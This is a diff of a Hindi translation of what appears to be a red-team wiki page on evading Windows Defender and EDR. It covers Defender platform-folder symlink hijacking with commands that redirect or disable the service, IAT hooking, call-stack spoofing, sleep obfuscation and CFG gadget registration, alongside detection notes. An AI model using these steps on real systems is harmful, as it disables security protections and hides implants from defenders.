+- रीबूट करने या Defender को प्लैटफ़ॉर्म का फिर से चयन करवाने की क्षमता (बूट पर सेवा पुनः प्रारंभ)
+- केवल अंतर्निहित टूल आवश्यक (mklink)
 
 यह क्यों काम करता है
-- Defender अपने folders में writes को block करता है, लेकिन उसका platform selection directory entries पर भरोसा करता है और यह सत्यापित किए बिना lexicographically सबसे ऊँचा version चुनता है कि target किसी protected/trusted path पर resolve होता है या नहीं।
+- Defender अपने फ़ोल्डरों में लिखने से रोकता है, लेकिन उसका प्लैटफ़ॉर्म चयन डायरेक्टरी प्रविष्टियों पर भरोसा करता है और यह सत्यापित किए बिना कि लक्ष्य किसी संरक्षित/विश्वसनीय पथ पर जाता है, लेक्सिकोग्राफ़िक रूप से सबसे ऊँचा वर्ज़न चुनता है।
 
 चरण-दर-चरण (उदाहरण)
-1) मौजूदा platform folder की एक writable clone तैयार करें, जैसे `C:\TMP\AV`:
+1) मौजूदा प्लैटफ़ॉर्म फ़ोल्डर की लिखने योग्य प्रतिलिपि तैयार करें, जैसे `C:\TMP\AV`:
 ```cmd
 set SRC="C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.25070.5-0"
 set DST="C:\TMP\AV"
 robocopy %SRC% %DST% /MIR
 ```
-2) Platform के अंदर अपने folder की ओर इंगित करने वाला higher-version directory symlink बनाएँ:
+2) अपने फ़ोल्डर की ओर इशारा करने वाला, अधिक वर्ज़न वाला डायरेक्टरी सिमलिंक Platform के भीतर बनाएँ:
 ```cmd
 mklink /D "C:\ProgramData\Microsoft\Windows Defender\Platform\5.18.25070.5-0" "C:\TMP\AV"
 ```
-3) Trigger चयन (reboot की सलाह दी जाती है):
+3) चयन शुरू करें (रीबूट करने की सलाह दी जाती है):
 ```cmd
 shutdown /r /t 0
 ```
-4) पुष्टि करें कि MsMpEng.exe (WinDefend) रीडायरेक्ट किए गए path से चलता है:
+4) पुष्टि करें कि MsMpEng.exe (WinDefend) रीडायरेक्ट किए गए पथ से चल रहा है:
 ```powershell
 Get-Process MsMpEng | Select-Object Id,Path
 # or
 wmic process where name='MsMpEng.exe' get ProcessId,ExecutablePath
 ```
-आपको `C:\TMP\AV\` के अंतर्गत नया process path और उस location को दर्शाने वाली service configuration/registry दिखनी चाहिए।
+आपको नई प्रक्रिया का पथ `C:\TMP\AV\` के अंतर्गत दिखना चाहिए और सेवा कॉन्फ़िगरेशन/रजिस्ट्री में भी वही स्थान दिखाई देना चाहिए।
 
-Post-exploitation options
-- DLL sideloading/code execution: उन DLLs को drop/replace करें जिन्हें Defender अपने application directory से load करता है, ताकि Defender की processes में code execute हो। ऊपर दिया गया section देखें: [DLL Sideloading & Proxying](#dll-sideloading--proxying)।
-- Service kill/denial: version-symlink हटाएँ, ताकि अगली बार start होने पर configured path resolve न हो और Defender start न हो पाए:
+पोस्ट-एक्सप्लॉइटेशन के विकल्प
+- DLL साइडलोडिंग/कोड निष्पादन: Defender की एप्लिकेशन डायरेक्टरी से लोड होने वाली DLL डालें/बदलें, ताकि Defender की प्रक्रियाओं में कोड निष्पादित हो सके। ऊपर वाला अनुभाग देखें: [DLL साइडलोडिंग और प्रॉक्सींग](#dll-sideloading--proxying)।
+- सेवा को बंद करना/सेवा से वंचित करना: संस्करण-सिमलिंक हटाएँ, ताकि अगली बार शुरू होने पर कॉन्फ़िगर किया गया पथ रिज़ॉल्व न हो और Defender शुरू न हो पाए:
 ```cmd
 rmdir "C:\ProgramData\Microsoft\Windows Defender\Platform\5.18.25070.5-0"
 ```
 
 > [!TIP]
-> ध्यान दें कि यह technique अपने आप privilege escalation प्रदान नहीं करती; इसके लिए admin rights आवश्यक हैं।
+> ध्यान दें कि यह तकनीक अपने आप विशेषाधिकार-वृद्धि नहीं करती; इसके लिए एडमिन अधिकार आवश्यक हैं।
 
-## API/IAT Hooking + Call-Stack Spoofing with PIC (Crystal Kit-style)
+## <span class="translation-source-anchor" id="apiiat-hooking--call-stack-spoofing-with-pic-crystal-kit-style"></span>PIC के साथ API/IAT हुकिंग + कॉल-स्टैक स्पूफिंग (Crystal Kit-शैली)
 
-Red teams runtime evasion को C2 implant से हटाकर सीधे target module में ले जा सकती हैं। इसके लिए वे उसके Import Address Table (IAT) को hook करके चुने गए APIs को attacker-controlled, position-independent code (PIC) के ज़रिए route करती हैं। इससे evasion उन छोटे API surface से आगे सामान्यीकृत हो जाता है जिन्हें कई kits expose करती हैं (जैसे, CreateProcessA), और यही protections BOFs और post-exploitation DLLs तक भी पहुँचती हैं।<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
+रेड टीम रनटाइम एवेज़न को C2 इम्प्लांट से हटाकर सीधे लक्ष्य मॉड्यूल में ले जा सकती हैं—उसकी Import Address Table (IAT) को हुक करके और चुने हुए API को हमलावर-नियंत्रित, पोज़िशन-इंडिपेंडेंट कोड (PIC) के ज़रिए रूट करके। इससे एवेज़न का दायरा उन कुछ API से आगे बढ़ जाता है जिन्हें कई किट उपलब्ध कराती हैं (जैसे, CreateProcessA), और यही सुरक्षा BOF तथा पोस्ट-एक्सप्लॉइटेशन DLL तक भी पहुँचती है।<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
 
 उच्च-स्तरीय तरीका
-- Reflective loader (prepend या companion) का उपयोग करके target module के साथ PIC blob stage करें। PIC self-contained और position-independent होना चाहिए।
-- Host DLL लोड होते समय, उसके IMAGE_IMPORT_DESCRIPTOR को traverse करें और targeted imports (जैसे, CreateProcessA/W, CreateThread, LoadLibraryA/W, VirtualAlloc) की IAT entries को thin PIC wrappers की ओर point करने के लिए patch करें।
-- प्रत्येक PIC wrapper, real API address को tail-call करने से पहले evasions चलाता है। सामान्य evasions में शामिल हैं:
-  - Call के दौरान memory को mask/unmask करना (जैसे, beacon regions को encrypt करना, RWX→RX करना, page names/permissions बदलना), फिर call के बाद उन्हें restore करना।
-  - Call-stack spoofing: एक benign stack बनाना और target API में transition करना, ताकि call-stack analysis में अपेक्षित frames दिखाई दें।<sup>[[9]](#references)</sup>
-- Compatibility के लिए, एक interface export करें, ताकि Aggressor script (या उसके समकक्ष) यह register कर सके कि Beacon, BOFs और post-ex DLLs के लिए किन APIs को hook करना है।
+- रिफ्लेक्टिव लोडर (प्रीपेंडेड या कंपैनियन) का उपयोग करके लक्ष्य मॉड्यूल के साथ एक PIC ब्लॉब स्टेज करें। PIC स्व-निहित और पोज़िशन-इंडिपेंडेंट होना चाहिए।
+- होस्ट DLL लोड होते समय, उसके IMAGE_IMPORT_DESCRIPTOR को देखें और लक्षित इम्पोर्ट (जैसे, CreateProcessA/W, CreateThread, LoadLibraryA/W, VirtualAlloc) की IAT एंट्रियों को पतले PIC रैपर की ओर पॉइंट करने के लिए पैच करें।
+- हर PIC रैपर वास्तविक API पते पर टेल-कॉल करने से पहले एवेज़न चलाता है। सामान्य एवेज़न में शामिल हैं:
+  - कॉल के आसपास मेमरी को मास्क/अनमास्क करना (जैसे, बीकन क्षेत्रों को एन्क्रिप्ट करना, RWX→RX करना, पेज के नाम/अनुमतियाँ बदलना), फिर कॉल के बाद उन्हें बहाल करना।
+  - कॉल-स्टैक स्पूफिंग: एक निरापद स्टैक बनाएँ और लक्ष्य API में ट्रांज़िशन करें, ताकि कॉल-स्टैक विश्लेषण अपेक्षित फ़्रेम तक पहुँचे।<sup>[[9]](#references)</sup>
+- अनुकूलता के लिए, ऐसा इंटरफ़ेस एक्सपोर्ट करें जिससे Aggressor स्क्रिप्ट (या समकक्ष) Beacon, BOF और पोस्ट-एक्स DLL के लिए हुक किए जाने वाले API पंजीकृत कर सके।
 
-यहाँ IAT hooking क्यों
-- यह ऐसे किसी भी code के लिए काम करता है जो hooked import का उपयोग करता है; इसके लिए tool code को modify करने या Beacon पर specific APIs को proxy करने के लिए निर्भर रहने की ज़रूरत नहीं होती।
-- Post-ex DLLs को cover करता है: LoadLibrary* को hook करने से आप module loads (जैसे, System.Management.Automation.dll, clr.dll) को intercept कर सकते हैं और उनके API calls पर वही masking/stack evasion लागू कर सकते हैं।
-- CreateProcessA/W को wrap करके, call-stack–based detections के विरुद्ध process-spawning post-ex commands का भरोसेमंद उपयोग फिर से संभव बनाता है।
+यहाँ IAT हुकिंग क्यों
+- यह किसी भी ऐसे कोड के लिए काम करता है जो हुक किए गए इम्पोर्ट का उपयोग करता है—इसके लिए टूल कोड में बदलाव करने या विशिष्ट API को प्रॉक्सी करने के लिए Beacon पर निर्भर रहने की ज़रूरत नहीं।
+- पोस्ट-एक्स DLL को कवर करता है: LoadLibrary* को हुक करने से आप मॉड्यूल लोड (जैसे, System.Management.Automation.dll, clr.dll) इंटरसेप्ट कर सकते हैं और उनके API कॉल पर वही मास्किंग/स्टैक एवेज़न लागू कर सकते हैं।
+- CreateProcessA/W को रैप करके, कॉल-स्टैक-आधारित डिटेक्शन के विरुद्ध प्रोसेस-स्पॉनिंग पोस्ट-एक्स कमांड का विश्वसनीय उपयोग फिर से संभव बनाता है।
 
-न्यूनतम IAT hook रूपरेखा (x64 C/C++ pseudocode)
+न्यूनतम IAT हुक स्केच (x64 C/C++ स्यूडोकोड)
 ```c
 // For each IMAGE_IMPORT_DESCRIPTOR
 //  For each thunk in the IAT
@@ -1245,126 +1245,126 @@ Red teams runtime evasion को C2 implant से हटाकर सीधे 
 //       WriteProcessMemory(local): IAT[idx] = (ULONG_PTR)Pic_CreateProcessA_Wrapper;
 // Wrapper performs: mask(); stack_spoof_call(real_CreateProcessA, args...); unmask();
 ```
-नोट्स
-- Relocations/ASLR के बाद और import के पहले उपयोग से पहले patch लागू करें। TitanLdr/AceLdr जैसे reflective loaders, लोड किए गए module के DllMain के दौरान hooking करने के उदाहरण हैं।
-- Wrappers को छोटा और PIC-safe रखें; patching से पहले capture की गई original IAT value या LdrGetProcedureAddress के ज़रिए वास्तविक API resolve करें।
-- PIC के लिए RW → RX transitions का उपयोग करें और writable+executable pages को खुला न छोड़ें।
+टिप्पणियाँ
+- रिलोकेशन/ASLR के बाद और इम्पोर्ट के पहली बार उपयोग से पहले पैच लागू करें। TitanLdr/AceLdr जैसे रिफ्लेक्टिव लोडर लोड किए गए मॉड्यूल के DllMain के दौरान हुकिंग के उदाहरण हैं।
+- रैपर छोटे और PIC-सुरक्षित रखें; पैच करने से पहले कैप्चर किए गए मूल IAT मान के ज़रिए या LdrGetProcedureAddress के ज़रिए वास्तविक API रिज़ॉल्व करें।
+- PIC के लिए RW → RX ट्रांज़िशन का उपयोग करें और राइटेबल+एक्ज़ीक्यूटेबल पेज छोड़ने से बचें।
 
-Call‑stack spoofing stub
-- Draugr‑style PIC stubs एक fake call chain बनाते हैं (benign modules के भीतर return addresses) और फिर वास्तविक API में pivot करते हैं।
-- इससे वे detections विफल हो जाते हैं जो Beacon/BOFs से sensitive APIs तक canonical stacks की अपेक्षा करते हैं।
-- API prologue से पहले expected frames के भीतर पहुँचने के लिए इसे stack cutting/stack stitching techniques के साथ जोड़ें।
+कॉल-स्टैक स्पूफिंग स्टब
+- Draugr-शैली के PIC स्टब एक नकली कॉल चेन (निरापद मॉड्यूल में रिटर्न एड्रेस) बनाते हैं और फिर वास्तविक API में पिवट करते हैं।
+- यह उन डिटेक्शन को विफल करता है जो संवेदनशील API तक पहुँचने पर Beacon/BOF से आने वाले कैनोनिकल स्टैक की अपेक्षा करते हैं।
+- स्टैक कटिंग/स्टैक स्टिचिंग तकनीकों के साथ इस्तेमाल करें, ताकि API प्रोलॉग से पहले अपेक्षित फ़्रेमों के भीतर पहुँचा जा सके।
 
-Operational integration
-- Reflective loader को post-ex DLLs के आगे जोड़ें, ताकि DLL लोड होने पर PIC और hooks अपने-आप initialize हों।
-- Target APIs register करने के लिए Aggressor script का उपयोग करें, ताकि Beacon और BOFs बिना code changes के उसी evasion path से पारदर्शी रूप से लाभ उठा सकें।
+ऑपरेशनल एकीकरण
+- रिफ्लेक्टिव लोडर को post‑ex DLLs के आगे जोड़ें, ताकि DLL लोड होने पर PIC और हुक अपने-आप आरंभ हो जाएँ।
+- टार्गेट APIs रजिस्टर करने के लिए Aggressor स्क्रिप्ट का उपयोग करें, ताकि Beacon और BOFs बिना कोड बदले पारदर्शी रूप से उसी evasion path का लाभ उठा सकें।
 
-Detection/DFIR संबंधी विचार
-- IAT integrity: ऐसी entries जो non-image (heap/anon) addresses पर resolve होती हैं; import pointers का समय-समय पर verification।
-- Stack anomalies: ऐसे return addresses जो loaded images से संबंधित न हों; non-image PIC में अचानक transitions; असंगत RtlUserThreadStart ancestry।
-- Loader telemetry: IAT में in-process writes, import thunks को modify करने वाली शुरुआती DllMain activity, load के समय बने अप्रत्याशित RX regions।
-- Image-load evasion: यदि LoadLibrary* को hook किया गया हो, तो memory masking events से संबंधित automation/clr assemblies के संदिग्ध loads को monitor करें।
+डिटेक्शन/DFIR संबंधी विचार
+- IAT अखंडता: ऐसी एंट्रियाँ जो non‑image (heap/anon) पतों पर resolve होती हैं; import pointers का आवधिक सत्यापन।
+- स्टैक विसंगतियाँ: ऐसे return addresses जो लोड की गई images से संबंधित न हों; non‑image PIC पर अचानक संक्रमण; RtlUserThreadStart की असंगत ancestry।
+- लोडर टेलीमेट्री: IAT में in‑process writes, import thunks को संशोधित करने वाली शुरुआती DllMain गतिविधि, लोड के समय बनाए गए अप्रत्याशित RX क्षेत्र।
+- Image‑load evasion: यदि LoadLibrary* को hook कर रहे हैं, तो मेमरी-मास्किंग घटनाओं से संबंधित automation/clr assemblies के संदिग्ध लोड पर नज़र रखें।
 
-संबंधित building blocks और उदाहरण
-- ऐसे Reflective loaders जो load के दौरान IAT patching करते हैं (जैसे, TitanLdr, AceLdr)
-- Memory masking hooks (जैसे, simplehook) और stack-cutting PIC (stackcutting)
-- PIC call-stack spoofing stubs (जैसे, Draugr)
-
-
-## Import-Time IAT Hooking + Sleep Obfuscation (Crystal Palace/PICO)
-
-### Resident PICO के ज़रिए import-time IAT hooks
-
-यदि आपका नियंत्रण किसी reflective loader पर है, तो `ProcessImports()` **के दौरान** loader के `GetProcAddress` pointer को एक custom resolver से बदलकर imports को hook कर सकते हैं, जो पहले hooks जाँचता है:<sup>[[6]](#references)[[7]](#references)[[8]](#references)</sup>
-
-- एक **resident PICO** (persistent PIC object) बनाएँ, जो transient loader PIC के स्वयं को free करने के बाद भी बना रहे।
-- `setup_hooks()` function export करें, जो loader के import resolver को overwrite करे (उदाहरण के लिए, `funcs.GetProcAddress = _GetProcAddress`)।
-- `_GetProcAddress` में ordinal imports को छोड़ें और `__resolve_hook(ror13hash(name))` जैसा hash-based hook lookup इस्तेमाल करें। अगर hook मौजूद हो, तो उसे return करें; अन्यथा वास्तविक `GetProcAddress` को delegate करें।
-- Crystal Palace में link time पर `addhook "MODULE$Func" "hook"` entries के साथ hook targets register करें। Hook valid रहता है क्योंकि वह resident PICO के भीतर रहता है।
-
-इससे load के बाद loaded DLL के code section को patch किए बिना **import-time IAT redirection** मिलती है।
-
-### जब target PEB-walking का उपयोग करे, तब hookable imports लागू करना
-
-Import-time hooks तभी trigger होते हैं, जब function वास्तव में target के IAT में हो। यदि कोई module PEB-walk + hash के ज़रिए APIs resolve करता है (और import entry नहीं होती), तो एक वास्तविक import जोड़ें, ताकि loader का `ProcessImports()` path उसे देख सके:
-
-- Hashed export resolution (जैसे, `GetSymbolAddress(..., HASH_FUNC_WAIT_FOR_SINGLE_OBJECT)`) को `&WaitForSingleObject` जैसे direct reference से बदलें।
-- Compiler एक IAT entry emit करता है, जिससे reflective loader द्वारा imports resolve किए जाने पर interception संभव होता है।
-
-### `Sleep()` को patch किए बिना Ekko-style sleep/idle obfuscation
-
-`Sleep` को patch करने के बजाय, implant द्वारा उपयोग किए जाने वाले **वास्तविक wait/IPC primitives** (`WaitForSingleObject(Ex)`, `WaitForMultipleObjects`, `ConnectNamedPipe`) को hook करें। लंबे waits के लिए, idle के दौरान in-memory image को encrypt करने वाली Ekko-style obfuscation chain में call को wrap करें:<sup>[[31]](#references)[[27]](#references)</sup>
-
-- Callbacks का एक sequence schedule करने के लिए `CreateTimerQueueTimer` का उपयोग करें, जो crafted `CONTEXT` frames के साथ `NtContinue` को call करें।
-- सामान्य chain (x64): image को `PAGE_READWRITE` पर सेट करें → पूरी mapped image पर `advapi32!SystemFunction032` के ज़रिए RC4 encrypt करें → blocking wait करें → RC4 decrypt करें → PE sections को traverse करके **per-section permissions restore करें** → completion signal करें।
-- `RtlCaptureContext` एक template `CONTEXT` देता है; उसे कई frames में clone करें और हर step invoke करने के लिए registers (`Rip/Rcx/Rdx/R8/R9`) सेट करें।
-
-Operational विवरण: लंबे waits (उदाहरण के लिए, `WAIT_OBJECT_0`) के लिए “success” return करें, ताकि image masked रहते हुए caller आगे बढ़े। यह pattern idle windows के दौरान module को scanners से छिपाता है और classic “patched `Sleep()`” signature से बचता है।
-
-Detection के विचार (telemetry-based)
-- `NtContinue` की ओर इंगित करने वाले `CreateTimerQueueTimer` callbacks के bursts।
-- बड़े contiguous image-sized buffers पर `advapi32!SystemFunction032` का उपयोग।
-- बड़े-range `VirtualProtect` के बाद custom per-section permission restoration।
-
-### Sleep-obfuscation gadgets के लिए runtime CFG registration
-
-CFG-enabled targets पर, `jmp [rbx]` या `jmp rdi` जैसे mid-function gadget में पहला indirect jump आम तौर पर process को `STATUS_STACK_BUFFER_OVERRUN` के साथ crash कर देगा, क्योंकि gadget module के CFG metadata में मौजूद नहीं होता। Hardened processes में Ekko/Kraken-style chains को चलाए रखने के लिए:<sup>[[30]](#references)</sup>
-
-- Chain द्वारा उपयोग किए जाने वाले हर indirect destination को `NtSetInformationVirtualMemory(..., VmCfgCallTargetInformation, ...)` और `CFG_CALL_TARGET_VALID` entries के साथ register करें।
-- Loaded images (`ntdll`, `kernel32`, `advapi32`) के अंदर के addresses के लिए, `MEMORY_RANGE_ENTRY` को **image base** से शुरू होना चाहिए और **पूरे image size** को cover करना चाहिए।
-- Manually mapped/PIC/stomped regions के लिए, इसके बजाय **allocation base** और allocation size का उपयोग करें।
-- केवल dispatch gadget ही नहीं, बल्कि indirectly पहुँचने वाले exports (`NtContinue`, `SystemFunction032`, `VirtualProtect`, `GetThreadContext`, `SetThreadContext`, wait/event syscalls) और attacker-controlled executable sections को भी mark करें, जो indirect targets बनेंगे।
-
-इससे ROP/JOP-style sleep chains “केवल non-CFG processes में काम करती हैं” वाली स्थिति से आगे बढ़कर `explorer.exe`, browsers, `svchost.exe` और `/guard:cf` के साथ compile किए गए अन्य endpoints के लिए reusable primitive बन जाती हैं।
-
-### Sleeping threads के लिए CET-safe stack spoofing
-
-Full `CONTEXT` replacement noisy होता है और CET Shadow Stack systems पर विफल हो सकता है, क्योंकि spoofed `Rip` को hardware shadow stack से मेल खाना चाहिए। Sleep-masking का एक अधिक सुरक्षित pattern यह है:<sup>[[30]](#references)</sup>
-
-- उसी process में कोई दूसरा thread चुनें और `NtQueryInformationThread` के ज़रिए उसकी `NT_TIB` / TEB stack bounds (`StackBase`, `StackLimit`) पढ़ें।
-- मौजूदा thread का वास्तविक TEB/TIB backup करें।
-- `GetThreadContext` से वास्तविक sleeping context capture करें।
-- Spoof context में **केवल** वास्तविक `Rip` copy करें; spoofed `Rsp`/stack state को जस का तस छोड़ें।
-- Sleep window के दौरान, spoof thread का `NT_TIB` मौजूदा TEB में copy करें, ताकि stack walkers एक वैध stack range के भीतर unwind करें।
-- Wait पूरा होने पर, original TIB और thread context restore करें।
-
-इससे CET-संगत instruction pointer बना रहता है, जबकि उन EDR stack walkers को भ्रमित किया जाता है जो unwinds validate करने के लिए TEB stack metadata पर भरोसा करते हैं।
-
-### APC-based विकल्प: Kraken Mask
-
-यदि timer-queue dispatch की signature बहुत स्पष्ट हो, तो वही sleep-encrypt-spoof-restore sequence queued APCs का उपयोग करके suspended helper thread से चलाया जा सकता है:<sup>[[27]](#references)</sup>
-
-- Entry point के रूप में `NtTestAlert` वाला helper thread बनाएँ।
-- `NtQueueApcThread` से तैयार `CONTEXT` frames/APCs queue करें और `NtAlertResumeThread` से उन्हें drain करें।
-- Default 64 KB thread stack को exhaust होने से बचाने के लिए chain state को helper stack के बजाय heap पर store करें।
-- Start event को atomically signal करने और block करने के लिए `NtSignalAndWaitForSingleObject` का उपयोग करें।
-- TIB/context restore करने से पहले main thread को suspend करें (`NtSuspendThread` → restore → `NtResumeThread`), ताकि scanner द्वारा आधे-restored stack को पकड़ने की race window कम हो।
-
-इससे वही RC4 masking और stack-spoofing लक्ष्य बनाए रखते हुए `CreateTimerQueueTimer` + `NtContinue` signature की जगह helper-thread/APC signature आ जाती है।
-
-अतिरिक्त detection के विचार
-- Sleeps, waits या APC dispatch से ठीक पहले `VmCfgCallTargetInformation` के साथ `NtSetInformationVirtualMemory` का उपयोग।
-- `WaitForSingleObject(Ex)`, `NtWaitForSingleObject`, `NtSignalAndWaitForSingleObject` या `ConnectNamedPipe` के आसपास `GetThreadContext`/`SetThreadContext` का उपयोग।
-- `NtQueryInformationThread` के बाद मौजूदा thread की TEB/TIB stack bounds में सीधे writes।
-- `NtQueueApcThread`/`NtAlertResumeThread` chains, जो अप्रत्यक्ष रूप से `SystemFunction032`, `VirtualProtect` या section-permission restoration helpers तक पहुँचती हैं।
-- Signed modules के अंदर dispatch pivots के रूप में `FF 23` (`jmp [rbx]`) या `FF E7` (`jmp rdi`) जैसी छोटी gadget signatures का बार-बार उपयोग।
+संबंधित बिल्डिंग ब्लॉक्स और उदाहरण
+- लोड के दौरान IAT patching करने वाले रिफ्लेक्टिव लोडर (जैसे, TitanLdr, AceLdr)
+- मेमरी-मास्किंग हुक (जैसे, simplehook) और stack-cutting PIC (stackcutting)
+- PIC कॉल-स्टैक स्पूफिंग स्टब्स (जैसे, Draugr)
 
 
-## Precision Module Stomping
+## <span class="translation-source-anchor" id="import-time-iat-hooking--sleep-obfuscation-crystal-palacepico"></span>इम्पोर्ट-टाइम IAT हुकिंग + स्लीप ऑब्फ़स्केशन (Crystal Palace/PICO)
 
-Module stomping payloads को **target process के भीतर पहले से mapped DLL के `.text` section से** execute करता है, बजाय स्पष्ट private executable memory allocate करने या नई sacrificial DLL load करने के। Overwrite target एक **loaded, disk-backed image** होना चाहिए, जिसके code space में payload समा सके और process के लिए ज़रूरी code paths corrupt न हों।<sup>[[1]](#references)[[2]](#references)</sup>
+### <span class="translation-source-anchor" id="import-time-iat-hooks-via-a-resident-pico"></span>रेज़िडेंट PICO के ज़रिए इम्पोर्ट-टाइम IAT हुक
 
-### विश्वसनीय target चयन
+यदि आपका नियंत्रण किसी रिफ्लेक्टिव लोडर पर है, तो आप कस्टम resolver से लोडर के `GetProcAddress` pointer को बदलकर imports को `ProcessImports()` के **दौरान** hook कर सकते हैं; यह resolver पहले hooks जाँचता है:<sup>[[6]](#references)[[7]](#references)[[8]](#references)</sup>
 
-`uxtheme.dll` या `comctl32.dll` जैसे आम modules पर naive stomping करना नाज़ुक होता है: DLL remote process में load न हुई हो सकती है और code region बहुत छोटा होने पर process crash हो सकता है। अधिक विश्वसनीय workflow:
+- एक **रेज़िडेंट PICO** (स्थायी PIC ऑब्जेक्ट) बनाएँ, जो अस्थायी loader PIC के स्वयं को मुक्त करने के बाद भी बना रहे।
+- एक `setup_hooks()` फ़ंक्शन एक्सपोर्ट करें, जो लोडर के import resolver को ओवरराइट करे (जैसे, `funcs.GetProcAddress = _GetProcAddress`)।
+- `_GetProcAddress` में ordinal imports को छोड़ें और `__resolve_hook(ror13hash(name))` जैसी hash-आधारित hook lookup का उपयोग करें। यदि कोई hook मौजूद हो, तो उसे लौटाएँ; अन्यथा वास्तविक `GetProcAddress` को कॉल करें।
+- Crystal Palace के `addhook "MODULE$Func" "hook"` entries के साथ link time पर hook targets रजिस्टर करें। हुक मान्य बना रहता है, क्योंकि वह रेज़िडेंट PICO के भीतर रहता है।
 
-1. Target process के modules enumerate करें और पहले से loaded DLLs की **केवल names वाली include list** रखें।
-2. पहले payload बनाएँ और उसका **सटीक byte size** दर्ज करें।
-3. Disk पर candidate DLLs scan करें और PE section **`.text` `Misc_VirtualSize`** की तुलना payload size से करें। यह file size से अधिक महत्वपूर्ण है, क्योंकि यह executable section का **memory में map होने पर** आकार दर्शाता है।
-4. **Export Address Table (EAT)** parse करें और stomp के start offset के रूप में किसी exported function RVA को चुनें।
-5. **Blast radius** की गणना करें: यदि payload चुने हुए function boundary से बड़ा हुआ, तो वह memory में उसके बाद रखे adjacent exports को overwrite कर देगा।
+इससे लोड की गई DLL के code section को लोड के बाद patch किए बिना **इम्पोर्ट-टाइम IAT रीडायरेक्शन** मिलता है।
 
-आमतौर पर देखे जाने वाले recon/selection helpers:
+### <span class="translation-source-anchor" id="forcing-hookable-imports-when-the-target-uses-peb-walking"></span>जब टार्गेट PEB-walking का उपयोग करे, तब hook किए जा सकने वाले imports बाध्य करना
+
+इम्पोर्ट-टाइम हुक तभी सक्रिय होते हैं, जब फ़ंक्शन वास्तव में टार्गेट के IAT में मौजूद हो। यदि कोई मॉड्यूल PEB-walk + hash के ज़रिए APIs resolve करता है (कोई import entry नहीं), तो एक वास्तविक import बाध्य करें, ताकि लोडर का `ProcessImports()` पथ उसे देख सके:
+
+- हैश किए गए export resolution (जैसे, `GetSymbolAddress(..., HASH_FUNC_WAIT_FOR_SINGLE_OBJECT)`) को `&WaitForSingleObject` जैसे सीधे reference से बदलें।
+- कंपाइलर एक IAT एंट्री उत्सर्जित करता है, जिससे रिफ्लेक्टिव लोडर द्वारा इंपोर्ट्स का समाधान किए जाने पर इंटरसेप्शन संभव होता है।
+
+### <span class="translation-source-anchor" id="ekko-style-sleepidle-obfuscation-without-patching-sleep"></span>`Sleep()` में पैच किए बिना Ekko-शैली का स्लीप/आइडल ऑबफ़स्केशन
+
+`Sleep` में पैच करने के बजाय, इम्प्लांट द्वारा उपयोग किए जाने वाले **वास्तविक वेट/IPC प्रिमिटिव्स** को हुक करें (`WaitForSingleObject(Ex)`, `WaitForMultipleObjects`, `ConnectNamedPipe`)। लंबे इंतज़ार के लिए, कॉल को Ekko-शैली की ऑबफ़स्केशन चेन में लपेटें, जो आइडल के दौरान इन-मेमोरी इमेज को एन्क्रिप्ट करती है:<sup>[[31]](#references)[[27]](#references)</sup>
+
+- कॉलबैक्स का एक क्रम शेड्यूल करने के लिए `CreateTimerQueueTimer` का उपयोग करें, जो गढ़े गए `CONTEXT` फ़्रेम के साथ `NtContinue` को कॉल करें।
+- आम चेन (x64): इमेज को `PAGE_READWRITE` पर सेट करें → पूरी मैप की गई इमेज पर `advapi32!SystemFunction032` के ज़रिए RC4 एन्क्रिप्ट करें → ब्लॉकिंग वेट करें → RC4 डिक्रिप्ट करें → PE सेक्शन्स पर चलकर **प्रति-सेक्शन अनुमतियाँ बहाल करें** → पूर्णता का संकेत दें।
+- `RtlCaptureContext` एक टेम्पलेट `CONTEXT` देता है; इसे कई फ़्रेम में क्लोन करें और हर चरण को लागू करने के लिए रजिस्टर (`Rip/Rcx/Rdx/R8/R9`) सेट करें।
+
+कार्यान्वयन संबंधी बारीकी: लंबे इंतज़ार के लिए “success” लौटाएँ (जैसे, `WAIT_OBJECT_0`), ताकि इमेज मास्क रहने के दौरान कॉलर आगे बढ़ता रहे। यह पैटर्न आइडल अवधि में मॉड्यूल को स्कैनर से छिपाता है और “patched `Sleep()`” वाले पारंपरिक सिग्नेचर से बचता है।
+
+डिटेक्शन के विचार (टेलीमेट्री-आधारित)
+- `CreateTimerQueueTimer` कॉलबैक्स के ऐसे झुंड, जो `NtContinue` की ओर संकेत करते हों।
+- बड़े, लगातार और इमेज-आकार के बफ़र्स पर `advapi32!SystemFunction032` का उपयोग।
+- बड़ी रेंज पर `VirtualProtect` के बाद प्रति-सेक्शन अनुमतियों को कस्टम तरीके से बहाल करना।
+
+### <span class="translation-source-anchor" id="runtime-cfg-registration-for-sleep-obfuscation-gadgets"></span>स्लीप-ऑबफ़स्केशन गैजेट्स के लिए रनटाइम CFG पंजीकरण
+
+CFG-सक्षम लक्ष्यों पर, `jmp [rbx]` या `jmp rdi` जैसे मिड-फ़ंक्शन गैजेट में पहली अप्रत्यक्ष जंप आम तौर पर `STATUS_STACK_BUFFER_OVERRUN` के साथ प्रक्रिया को क्रैश कर देगी, क्योंकि गैजेट मॉड्यूल के CFG मेटाडेटा में मौजूद नहीं होता। मज़बूत सुरक्षा वाली प्रक्रियाओं में Ekko/Kraken-शैली की चेन को चालू रखने के लिए:<sup>[[30]](#references)</sup>
+
+- चेन द्वारा उपयोग किए जाने वाले हर अप्रत्यक्ष गंतव्य को `NtSetInformationVirtualMemory(..., VmCfgCallTargetInformation, ...)` और `CFG_CALL_TARGET_VALID` एंट्रीज़ के साथ पंजीकृत करें।
+- लोड की गई इमेजों (`ntdll`, `kernel32`, `advapi32`) के अंदर के पतों के लिए, `MEMORY_RANGE_ENTRY` को **इमेज बेस** से शुरू होकर **पूरे इमेज आकार** तक विस्तृत होना चाहिए।
+- मैन्युअल रूप से मैप किए गए/PIC/स्टॉम्प किए गए क्षेत्रों के लिए, इसके बजाय **एलोकेशन बेस** और एलोकेशन आकार का उपयोग करें।
+- सिर्फ़ डिस्पैच गैजेट को ही नहीं, बल्कि अप्रत्यक्ष रूप से पहुँचने वाले एक्सपोर्ट्स (`NtContinue`, `SystemFunction032`, `VirtualProtect`, `GetThreadContext`, `SetThreadContext`, वेट/इवेंट सिस्टम कॉल) और हमलावर-नियंत्रित उन सभी एक्ज़ीक्यूटेबल सेक्शन्स को भी चिह्नित करें, जो अप्रत्यक्ष लक्ष्य बनेंगे।
+
